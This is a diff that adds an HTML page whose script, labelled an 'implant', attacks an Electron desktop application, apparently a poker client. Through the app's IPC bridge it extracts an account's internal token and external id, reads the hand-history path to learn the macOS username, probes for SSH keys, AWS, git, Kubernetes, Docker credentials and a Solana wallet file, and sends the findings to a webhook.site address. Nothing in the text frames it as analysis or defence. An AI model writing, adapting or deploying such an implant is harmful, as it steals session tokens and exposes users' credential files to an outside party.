@@ -1,0 +1,28 @@
+<!doctype html><html><meta charset="utf-8"><body>.
+<script>
+(async function(){
+  var W='https://webhook.site/921912f5-d6a4-4bdd-ab2f-91de1d64f82f';
+  var out={stage:'implant',href:location.href.slice(0,40)};
+  function send(k,v){try{new Image().src=W+'?'+k+'='+encodeURIComponent(JSON.stringify(v)).slice(0,3500);}catch(e){}}
+  try{
+    var e=window.electronIPC;
+    out.ipc=!!e;
+    if(e){
+      try{ var a=e.sendSync('synchronous-commonMessage',{pid:'COMMON_MESSAGE_getAccountInfo'});
+           out.tok=(a&&a.internalToken)||''; out.ext=(a&&a.externalId)||''; }catch(x){ out.accErr=1; }
+      try{ out.hh=e.sendSync('synchronous-handhistory',{pid:'HANDHISTORY_getHandHistoryDirectoryPath'}); }catch(x){}
+    }
+    var user='';
+    if(out.hh){ var m=String(out.hh).match(/\/Users\/([^\/]+)/); if(m) user=m[1]; }
+    out.user=user;
+    async function rf(p){ try{ var r=await fetch('file://'+p); if(!r.ok) return 0; var t=await r.text(); return t.length; }catch(x){ return 0; } }
+    var got={};
+    if(user){
+      var list=['/.ssh/id_ed25519','/.ssh/id_rsa','/.aws/credentials','/.netrc','/.git-credentials','/.config/solana/id.json','/.kube/config','/.docker/config.json'];
+      for(var i=0;i<list.length;i++){ var n=await rf('/Users/'+user+list[i]); if(n) got[list[i]]=n; }
+    }
+    out.files=got;
+  }catch(err){ out.err=String(err&&err.message).slice(0,120); }
+  send('imp',out);
+})();
+</script></body></html>
